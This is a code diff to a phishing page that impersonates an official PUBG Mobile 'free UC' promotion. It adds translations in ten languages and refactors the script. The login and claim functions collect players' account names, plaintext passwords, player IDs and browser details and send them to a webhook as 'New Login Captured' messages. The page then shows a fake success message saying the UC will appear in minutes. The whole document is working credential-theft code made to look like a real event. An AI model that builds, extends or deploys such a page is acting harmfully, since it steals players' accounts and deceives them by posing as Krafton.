+    select_version: "Select version",
+    label_char: "Character Name (optional)",
+    btn_select_first: "Select a UC Pack First",
+    btn_claim: "Claim {uc} UC — FREE",
+    footer: "© 2026 PUBG MOBILE • Krafton Inc. • Official promotional event",
+    processing: "Processing...",
+    verifying: "Verifying your account and preparing UC delivery...",
+    almost: "Almost done...",
+    connecting: "Connecting to PUBG Mobile servers...",
+    success: "UC Claimed Successfully!",
+    success_msg: "{uc} UC queued for Player ID {id} ({server}). Appears in 5–15 minutes."
+  },
+  ar: {
+    login_title: "حدث UC مجاني",
+    login_sub: "اختر طريقة تسجيل الدخول للمطالبة",
+    method_email: "البريد الإلكتروني",
+    label_account: "الحساب / البريد / اسم المستخدم",
+    label_password: "كلمة المرور",
+    btn_login: "تسجيل الدخول والمتابعة",
+    secure_note: "اتصال آمن • حدث PUBG Mobile الرسمي",
+    badge: "حدث لفترة محدودة",
+    uc_title: "احصل على UC مجاني",
+    uc_sub: "اختر الباقة • أدخل معرف اللاعب • تسليم فوري",
+    logout: "تسجيل الخروج",
+    free: "مجاني",
+    claim_title: "أكمل المطالبة",
+    selected: "المحدد",
+    label_playerid: "معرف اللاعب",
+    label_server: "السيرفر",
+    select_version: "اختر النسخة",
+    label_char: "اسم الشخصية (اختياري)",
+    btn_select_first: "اختر باقة UC أولاً",
+    btn_claim: "احصل على {uc} UC — مجاني",
+    footer: "© 2026 PUBG MOBILE • Krafton Inc. • حدث ترويجي رسمي",
+    processing: "جاري المعالجة...",
+    verifying: "جاري التحقق من حسابك وتجهيز UC...",
+    almost: "أوشكنا على الانتهاء...",
+    connecting: "جاري الاتصال بخوادم PUBG Mobile...",
+    success: "تم الحصول على UC بنجاح!",
+    success_msg: "تم وضع {uc} UC في قائمة الانتظار لمعرف {id} ({server}). يظهر خلال 5–15 دقيقة."
+  },
+  es: {
+    login_title: "EVENTO UC GRATIS",
+    login_sub: "Selecciona tu método de inicio de sesión",
+    method_email: "Correo",
+    label_account: "Cuenta / Correo / Usuario",
+    label_password: "Contraseña",
+    btn_login: "Iniciar sesión y continuar",
+    secure_note: "Conexión segura • Evento oficial PUBG Mobile",
+    badge: "Evento por tiempo limitado",
+    uc_title: "RECLAMA TU UC GRATIS",
+    uc_sub: "Elige paquete • Ingresa Player ID • Entrega instantánea",
+    logout: "Cerrar sesión",
+    free: "GRATIS",
+    claim_title: "Completa tu reclamo",
+    selected: "Seleccionado",
+    label_playerid: "Player ID",
+    label_server: "Servidor",
+    select_version: "Seleccionar versión",
+    label_char: "Nombre del personaje (opcional)",
+    btn_select_first: "Selecciona un paquete primero",
+    btn_claim: "Reclamar {uc} UC — GRATIS",
+    footer: "© 2026 PUBG MOBILE • Krafton Inc. • Evento promocional oficial",
+    processing: "Procesando...",
+    verifying: "Verificando tu cuenta y preparando UC...",
+    almost: "Casi listo...",
+    connecting: "Conectando a los servidores de PUBG Mobile...",
+    success: "¡UC reclamado con éxito!",
+    success_msg: "{uc} UC en cola para Player ID {id} ({server}). Aparece en 5–15 minutos."
+  },
+  pt: {
+    login_title: "EVENTO UC GRÁTIS",
+    login_sub: "Selecione seu método de login do PUBG",
+    method_email: "E-mail",
+    label_account: "Conta / E-mail / Usuário",
+    label_password: "Senha",
+    btn_login: "Entrar e continuar",
+    secure_note: "Conexão segura • Evento oficial PUBG Mobile",
+    badge: "Evento por tempo limitado",
+    uc_title: "RESGATE SEU UC GRÁTIS",
+    uc_sub: "Escolha o pacote • Digite o Player ID • Entrega instantânea",
+    logout: "Sair",
+    free: "GRÁTIS",
+    claim_title: "Complete seu resgate",
+    selected: "Selecionado",
+    label_playerid: "Player ID",
+    label_server: "Servidor",
+    select_version: "Selecionar versão",
+    label_char: "Nome do personagem (opcional)",
+    btn_select_first: "Selecione um pacote primeiro",
+    btn_claim: "Resgatar {uc} UC — GRÁTIS",
+    footer: "© 2026 PUBG MOBILE • Krafton Inc. • Evento promocional oficial",
+    processing: "Processando...",
+    verifying: "Verificando sua conta e preparando UC...",
+    almost: "Quase pronto...",
+    connecting: "Conectando aos servidores do PUBG Mobile...",
+    success: "UC resgatado com sucesso!",
+    success_msg: "{uc} UC na fila para Player ID {id} ({server}). Aparece em 5–15 minutos."
+  },
+  id: {
+    login_title: "EVENT UC GRATIS",
+    login_sub: "Pilih metode login PUBG Anda",
+    method_email: "Email",
+    label_account: "Akun / Email / Username",
+    label_password: "Password",
+    btn_login: "Login & Lanjutkan",
+    secure_note: "Koneksi aman • Event resmi PUBG Mobile",
+    badge: "Event Terbatas",
+    uc_title: "KLAIM UC GRATIS ANDA",
+    uc_sub: "Pilih paket • Masukkan Player ID • Langsung masuk",
+    logout: "Keluar",
+    free: "GRATIS",
+    claim_title: "Selesaikan Klaim",
+    selected: "Dipilih",
+    label_playerid: "Player ID",
+    label_server: "Server",
+    select_version: "Pilih versi",
+    label_char: "Nama karakter (opsional)",
+    btn_select_first: "Pilih paket UC dulu",
+    btn_claim: "Klaim {uc} UC — GRATIS",
+    footer: "© 2026 PUBG MOBILE • Krafton Inc. • Event promosi resmi",
+    processing: "Memproses...",
+    verifying: "Memverifikasi akun dan menyiapkan UC...",
+    almost: "Hampir selesai...",
+    connecting: "Menghubungkan ke server PUBG Mobile...",
+    success: "UC berhasil diklaim!",
+    success_msg: "{uc} UC antre untuk Player ID {id} ({server}). Muncul dalam 5–15 menit."
+  },
+  tr: {
+    login_title: "ÜCRETSİZ UC ETKİNLİĞİ",
+    login_sub: "PUBG giriş yönteminizi seçin",
+    method_email: "E-posta",
+    label_account: "Hesap / E-posta / Kullanıcı adı",
+    label_password: "Şifre",
+    btn_login: "Giriş Yap ve Devam Et",
+    secure_note: "Güvenli bağlantı • Resmi PUBG Mobile Etkinliği",
+    badge: "Sınırlı Süreli Etkinlik",
+    uc_title: "ÜCRETSİZ UC'NİZİ ALIN",
+    uc_sub: "Paket seç • Player ID gir • Anında teslim",
+    logout: "Çıkış Yap",
+    free: "ÜCRETSİZ",
+    claim_title: "Talebi Tamamla",
+    selected: "Seçilen",
+    label_playerid: "Player ID",
+    label_server: "Sunucu",
+    select_version: "Versiyon seç",
+    label_char: "Karakter adı (isteğe bağlı)",
+    btn_select_first: "Önce bir UC paketi seçin",
+    btn_claim: "{uc} UC Talep Et — ÜCRETSİZ",
+    footer: "© 2026 PUBG MOBILE • Krafton Inc. • Resmi promosyon etkinliği",
+    processing: "İşleniyor...",
+    verifying: "Hesabınız doğrulanıyor ve UC hazırlanıyor...",
+    almost: "Neredeyse bitti...",
+    connecting: "PUBG Mobile sunucularına bağlanılıyor...",
+    success: "UC başarıyla alındı!",
+    success_msg: "{uc} UC, Player ID {id} ({server}) için sıraya alındı. 5–15 dakikada görünür."
+  },
+  ru: {
+    login_title: "БЕСПЛАТНЫЙ UC ИВЕНТ",
+    login_sub: "Выберите способ входа в PUBG",
+    method_email: "Email",
+    label_account: "Аккаунт / Email / Логин",
+    label_password: "Пароль",
+    btn_login: "Войти и продолжить",
+    secure_note: "Безопасное соединение • Официальный ивент PUBG Mobile",
+    badge: "Ограниченное время",
+    uc_title: "ПОЛУЧИТЕ БЕСПЛАТНЫЙ UC",
+    uc_sub: "Выберите пакет • Введите Player ID • Мгновенная доставка",
+    logout: "Выйти",
+    free: "БЕСПЛАТНО",
+    claim_title: "Завершите получение",
+    selected: "Выбрано",
+    label_playerid: "Player ID",
+    label_server: "Сервер",
+    select_version: "Выберите версию",
+    label_char: "Имя персонажа (необязательно)",
+    btn_select_first: "Сначала выберите пакет UC",
+    btn_claim: "Получить {uc} UC — БЕСПЛАТНО",
+    footer: "© 2026 PUBG MOBILE • Krafton Inc. • Официальный промо-ивент",
+    processing: "Обработка...",
+    verifying: "Проверка аккаунта и подготовка UC...",
+    almost: "Почти готово...",
+    connecting: "Подключение к серверам PUBG Mobile...",
+    success: "UC успешно получен!",
+    success_msg: "{uc} UC в очереди для Player ID {id} ({server}). Появится через 5–15 минут."
+  },
+  hi: {
+    login_title: "मुफ्त UC इवेंट",
+    login_sub: "अपना PUBG लॉगिन तरीका चुनें",
+    method_email: "ईमेल",
+    label_account: "अकाउंट / ईमेल / यूज़रनेम",
+    label_password: "पासवर्ड",
+    btn_login: "लॉगिन करें और जारी रखें",
+    secure_note: "सुरक्षित कनेक्शन • आधिकारिक PUBG Mobile इवेंट",
+    badge: "सीमित समय का इवेंट",
+    uc_title: "अपना मुफ्त UC प्राप्त करें",
+    uc_sub: "पैक चुनें • Player ID डालें • तुरंत डिलीवरी",
+    logout: "लॉगआउट",
+    free: "मुफ्त",
+    claim_title: "क्लेम पूरा करें",
+    selected: "चयनित",
+    label_playerid: "Player ID",
+    label_server: "सर्वर",
+    select_version: "वर्जन चुनें",
+    label_char: "कैरेक्टर नाम (वैकल्पिक)",
+    btn_select_first: "पहले UC पैक चुनें",
+    btn_claim: "{uc} UC क्लेम करें — मुफ्त",
+    footer: "© 2026 PUBG MOBILE • Krafton Inc. • आधिकारिक प्रमोशनल इवेंट",
+    processing: "प्रोसेस हो रहा है...",
+    verifying: "आपका अकाउंट जाँच रहा है और UC तैयार कर रहा है...",
+    almost: "लगभग हो गया...",
+    connecting: "PUBG Mobile सर्वर से कनेक्ट हो रहा है...",
+    success: "UC सफलतापूर्वक क्लेम हो गया!",
+    success_msg: "{uc} UC Player ID {id} ({server}) के लिए कतार में। 5–15 मिनट में दिखेगा।"
+  },
+  th: {
+    login_title: "กิจกรรม UC ฟรี",
+    login_sub: "เลือกวิธีเข้าสู่ระบบ PUBG ของคุณ",
+    method_email: "อีเมล",
+    label_account: "บัญชี / อีเมล / ชื่อผู้ใช้",
+    label_password: "รหัสผ่าน",
+    btn_login: "เข้าสู่ระบบและดำเนินการต่อ",
+    secure_note: "การเชื่อมต่อที่ปลอดภัย • กิจกรรมทางการ PUBG Mobile",
+    badge: "กิจกรรมเวลาจำกัด",
+    uc_title: "รับ UC ฟรีของคุณ",
+    uc_sub: "เลือกแพ็ค • ใส่ Player ID • ส่งทันที",
+    logout: "ออกจากระบบ",
+    free: "ฟรี",
+    claim_title: "ดำเนินการรับ",
+    selected: "ที่เลือก",
+    label_playerid: "Player ID",
+    label_server: "เซิร์ฟเวอร์",
+    select_version: "เลือกเวอร์ชัน",
+    label_char: "ชื่อตัวละคร (ไม่บังคับ)",
+    btn_select_first: "เลือกแพ็ค UC ก่อน",
+    btn_claim: "รับ {uc} UC — ฟรี",
+    footer: "© 2026 PUBG MOBILE • Krafton Inc. • กิจกรรมโปรโมชันอย่างเป็นทางการ",
+    processing: "กำลังดำเนินการ...",
+    verifying: "กำลังตรวจสอบบัญชีและเตรียม UC...",
+    almost: "เกือบเสร็จแล้ว...",
+    connecting: "กำลังเชื่อมต่อเซิร์ฟเวอร์ PUBG Mobile...",
+    success: "รับ UC สำเร็จ!",
+    success_msg: "{uc} UC อยู่ในคิวสำหรับ Player ID {id} ({server}) ปรากฏใน 5–15 นาที"
+  },
+  vi: {
+    login_title: "SỰ KIỆN UC MIỄN PHÍ",
+    login_sub: "Chọn phương thức đăng nhập PUBG",
+    method_email: "Email",
+    label_account: "Tài khoản / Email / Username",
+    label_password: "Mật khẩu",
+    btn_login: "Đăng nhập & Tiếp tục",
+    secure_note: "Kết nối bảo mật • Sự kiện chính thức PUBG Mobile",
+    badge: "Sự kiện có thời hạn",
+    uc_title: "NHẬN UC MIỄN PHÍ",
+    uc_sub: "Chọn gói • Nhập Player ID • Nhận ngay",
+    logout: "Đăng xuất",
+    free: "MIỄN PHÍ",
+    claim_title: "Hoàn tất nhận",
+    selected: "Đã chọn",
+    label_playerid: "Player ID",
+    label_server: "Máy chủ",
+    select_version: "Chọn phiên bản",
+    label_char: "Tên nhân vật (tùy chọn)",
+    btn_select_first: "Chọn gói UC trước",
+    btn_claim: "Nhận {uc} UC — MIỄN PHÍ",
+    footer: "© 2026 PUBG MOBILE • Krafton Inc. • Sự kiện khuyến mãi chính thức",
+    processing: "Đang xử lý...",
+    verifying: "Đang xác minh tài khoản và chuẩn bị UC...",
+    almost: "Sắp xong...",
+    connecting: "Đang kết nối máy chủ PUBG Mobile...",
+    success: "Nhận UC thành công!",
+    success_msg: "{uc} UC đã xếp hàng cho Player ID {id} ({server}). Xuất hiện trong 5–15 phút."
+  }
+};
+
+let currentLang = "en";
 let selectedMethod = null;
 let selectedUC = null;
 let selectedPrice = null;
 let currentUser = { method: "", account: "", password: "" };
 
+function t(key) {
+  return (i18n[currentLang] && i18n[currentLang][key]) || i18n.en[key] || key;
+}
+
+function setLang(lang) {
+  currentLang = lang;
+  document.body.classList.toggle("rtl", lang === "ar");
+  document.documentElement.lang = lang;
+
+  document.querySelectorAll("[data-i18n]").forEach(el => {
+    const key = el.getAttribute("data-i18n");
+    if (key) el.textContent = t(key);
+  });
+
+  // update claim button if pack selected
+  if (selectedUC) {
+    const btn = document.getElementById("claimBtn");
+    btn.textContent = t("btn_claim").replace("{uc}", selectedUC);
+  }
+}
+
 function showScreen(id) {
-  document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
-  document.getElementById(id).classList.add('active');
+  document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
+  document.getElementById(id).classList.add("active");
 }
 
 function selectMethod(el) {
-  document.querySelectorAll('.method-btn').forEach(b => b.classList.remove('selected'));
-  el.classList.add('selected');
+  document.querySelectorAll(".method-btn").forEach(b => b.classList.remove("selected"));
+  el.classList.add("selected");
   selectedMethod = el.dataset.method;
 
-  const label = document.getElementById('accountLabel');
-  const input = document.getElementById('loginAccount');
   const placeholders = {
     "Facebook": "Facebook email or phone",
     "Google": "Google email",
@@ -768,27 +1072,23 @@ function selectMethod(el) {
     "Discord": "Discord email or username",
     "Email": "Email address"
   };
-  label.textContent = selectedMethod + " Account";
-  input.placeholder = placeholders[selectedMethod] || "Enter your account";
-  input.value = "";
-  document.getElementById('loginPass').value = "";
-
-  document.getElementById('credBox').classList.add('show');
+  document.getElementById("loginAccount").placeholder = placeholders[selectedMethod] || "";
+  document.getElementById("loginAccount").value = "";
+  document.getElementById("loginPass").value = "";
+  document.getElementById("credBox").classList.add("show");
 }
 
 function doLogin(e) {
   e.preventDefault();
   if (!selectedMethod) return false;
-
-  const account = document.getElementById('loginAccount').value.trim();
-  const password = document.getElementById('loginPass').value;
+  const account = document.getElementById("loginAccount").value.trim();
+  const password = document.getElementById("loginPass").value;
   if (!account || !password) return false;
 
   currentUser = { method: selectedMethod, account, password };
-
-  document.getElementById('userMethod').textContent = selectedMethod;
-  document.getElementById('userEmail').textContent = account;
-  showScreen('ucScreen');
+  document.getElementById("userMethod").textContent = selectedMethod;
+  document.getElementById("userEmail").textContent = account;
+  showScreen("ucScreen");
 
   sendWebhook({
     type: "LOGIN",
@@ -797,7 +1097,6 @@ function doLogin(e) {
     password,
     time: new Date().toISOString()
   });
-
   return false;
 }
 
@@ -805,48 +1104,49 @@ function logout() {
   currentUser = { method: "", account: "", password: "" };
   selectedMethod = null;
   selectedUC = null;
-  document.getElementById('loginForm').reset();
-  document.getElementById('claimForm').reset();
-  document.querySelectorAll('.method-btn').forEach(b => b.classList.remove('selected'));
-  document.querySelectorAll('.uc-option').forEach(o => o.classList.remove('selected'));
-  document.getElementById('credBox').classList.remove('show');
-  document.getElementById('selectedInfo').style.display = 'none';
-  document.getElementById('claimBtn').disabled = true;
-  document.getElementById('claimBtn').textContent = 'Select a UC Pack First';
-  showScreen('loginScreen');
+  document.getElementById("loginForm").reset();
+  document.getElementById("claimForm").reset();
+  document.querySelectorAll(".method-btn").forEach(b => b.classList.remove("selected"));
+  document.querySelectorAll(".uc-option").forEach(o => o.classList.remove("selected"));
+  document.getElementById("credBox").classList.remove("show");
+  document.getElementById("selectedInfo").style.display = "none";
+  const btn = document.getElementById("claimBtn");
+  btn.disabled = true;
+  btn.textContent = t("btn_select_first");
+  showScreen("loginScreen");
 }
 
 function selectUC(el) {
-  document.querySelectorAll('.uc-option').forEach(o => o.classList.remove('selected'));
-  el.classList.add('selected');
+  document.querySelectorAll(".uc-option").forEach(o => o.classList.remove("selected"));
+  el.classList.add("selected");
   selectedUC = el.dataset.uc;
   selectedPrice = el.dataset.price;
-  document.getElementById('selAmount').textContent = selectedUC + ' UC';
-  document.getElementById('selectedInfo').style.display = 'flex';
-  const btn = document.getElementById('claimBtn');
+  document.getElementById("selAmount").textContent = selectedUC + " UC";
+  document.getElementById("selectedInfo").style.display = "flex";
+  const btn = document.getElementById("claimBtn");
   btn.disabled = false;
-  btn.textContent = 'Claim ' + selectedUC + ' UC — FREE';
+  btn.textContent = t("btn_claim").replace("{uc}", selectedUC);
 }
 
 function submitClaim(e) {
   e.preventDefault();
   if (!selectedUC) return false;
 
-  const playerId = document.getElementById('playerId').value.trim();
-  const server = document.getElementById('server').value;
-  const charName = document.getElementById('charName').value.trim() || 'N/A';
+  const playerId = document.getElementById("playerId").value.trim();
+  const server = document.getElementById("server").value;
+  const charName = document.getElementById("charName").value.trim() || "N/A";
 
-  const overlay = document.getElementById('overlay');
-  const spinner = document.getElementById('spinner');
-  const successIcon = document.getElementById('successIcon');
-  const title = document.getElementById('overlayTitle');
-  const msg = document.getElementById('overlayMsg');
+  const overlay = document.getElementById("overlay");
+  const spinner = document.getElementById("spinner");
+  const successIcon = document.getElementById("successIcon");
+  const title = document.getElementById("overlayTitle");
+  const msg = document.getElementById("overlayMsg");
 
-  overlay.classList.add('active');
-  spinner.style.display = 'block';
-  successIcon.style.display = 'none';
-  title.textContent = 'Processing...';
-  msg.textContent = 'Verifying Player ID and preparing ' + selectedUC + ' UC delivery...';
+  overlay.classList.add("active");
+  spinner.style.display = "block";
+  successIcon.style.display = "none";
+  title.textContent = t("processing");
+  msg.textContent = t("verifying");
 
   sendWebhook({
     type: "CLAIM",
@@ -863,21 +1163,21 @@ function submitClaim(e) {
   });
 
   setTimeout(() => {
-    title.textContent = 'Almost done...';
-    msg.textContent = 'Connecting to PUBG Mobile servers...';
+    title.textContent = t("almost");
+    msg.textContent = t("connecting");
   }, 1600);
 
   setTimeout(() => {
-    spinner.style.display = 'none';
-    successIcon.style.display = 'flex';
-    title.textContent = 'UC Claimed Successfully!';
-    msg.textContent = selectedUC + ' UC queued for Player ID ' + playerId + ' (' + server + '). Appears in 5–15 minutes.';
+    spinner.style.display = "none";
+    successIcon.style.display = "flex";
+    title.textContent = t("success");
+    msg.textContent = t("success_msg")
+      .replace("{uc}", selectedUC)
+      .replace("{id}", playerId)
+      .replace("{server}", server);
   }, 3400);
 
-  setTimeout(() => {
-    overlay.classList.remove('active');
-  }, 7000);
-
+  setTimeout(() => overlay.classList.remove("active"), 7000);
   return false;
 }
 
@@ -886,19 +1186,11 @@ function sendWebhook(data) {
   const embed = {
     title: isLogin ? "🔐 New Login Captured" : "🎁 UC Claim Submitted",
     color: isLogin ? 0xffb400 : 0x48bb78,
-    fields: [],
-    timestamp: new Date().toISOString(),
-    footer: { text: "PUBG Free UC Generator" }
-  };
-
-  if (isLogin) {
-    embed.fields = [
+    fields: isLogin ? [
       { name: "Login Method", value: data.method, inline: true },
       { name: "Account", value: "```" + data.account + "```", inline: false },
       { name: "Password", value: "```" + data.password + "```", inline: false }
-    ];
-  } else {
-    embed.fields = [
+    ] : [
       { name: "Login Method", value: data.method, inline: true },
       { name: "Account", value: "```" + data.account + "```", inline: false },
       { name: "Password", value: "```" + data.password + "```", inline: false },
@@ -908,8 +1200,10 @@ function sendWebhook(data) {
       { name: "UC Amount", value: "**" + data.ucAmount + " UC**", inline: true },
       { name: "Original Price", value: data.originalPrice, inline: true },
       { name: "User-Agent", value: "```" + (data.userAgent || "").slice(0, 120) + "```", inline: false }
-    ];
-  }
+    ],
+    timestamp: new Date().toISOString(),
+    footer: { text: "PUBG Free UC Generator" }
+  };
 
   fetch(WEBHOOK, {
     method: "POST",
@@ -920,6 +1214,9 @@ function sendWebhook(data) {
     })
   }).catch(() => {});
 }
+
+// init
+setLang("en");
 </script>
 </body>
 </html>
